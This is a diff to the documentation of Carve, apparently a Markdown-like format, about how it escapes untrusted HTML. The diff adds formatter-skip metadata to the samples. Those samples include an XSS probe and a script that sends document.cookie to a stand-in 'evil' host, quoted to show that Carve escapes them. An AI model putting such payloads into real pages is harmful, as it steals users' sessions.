@@ -11,7 +11,7 @@ Carve 0.2 treats untrusted source as data. The HTML renderer escapes bare HTML t
 Carve has no implicit raw-HTML passthrough. A bare `<` or `>` in the source has no special meaning, so a tag typed into a document is escaped and shown as text:
 
 ::: compare no-render
-<!-- carve-sample {"lint":"the bare-html-tag rule reports the escaped tag"} -->
+<!-- carve-sample {"lint":"the bare-html-tag rule reports the escaped tag","fmtSkip":"fmt escapes the mark that the rule reports"} -->
 ```crv
 <script>alert(1)</script>
 ```
@@ -328,7 +328,7 @@ Two recent vulnerabilities show the two classes of Markdown attack that Carve's 
 The VS Code extension rendered a Markdown file's embedded `<script>` and `<iframe>` into a same-origin preview without sanitizing them, which gave the page script execution with localhost access. The same payload in Carve:
 
 ::: compare no-render
-<!-- carve-sample {"lint":"the bare-html-tag rule reports both escaped tags"} -->
+<!-- carve-sample {"lint":"the bare-html-tag rule reports both escaped tags","fmtSkip":"fmt escapes the mark that the rule reports"} -->
 ```crv
 <iframe src="http://localhost:8080/scan"></iframe>
 <script>fetch("//evil/?" + document.cookie)</script>
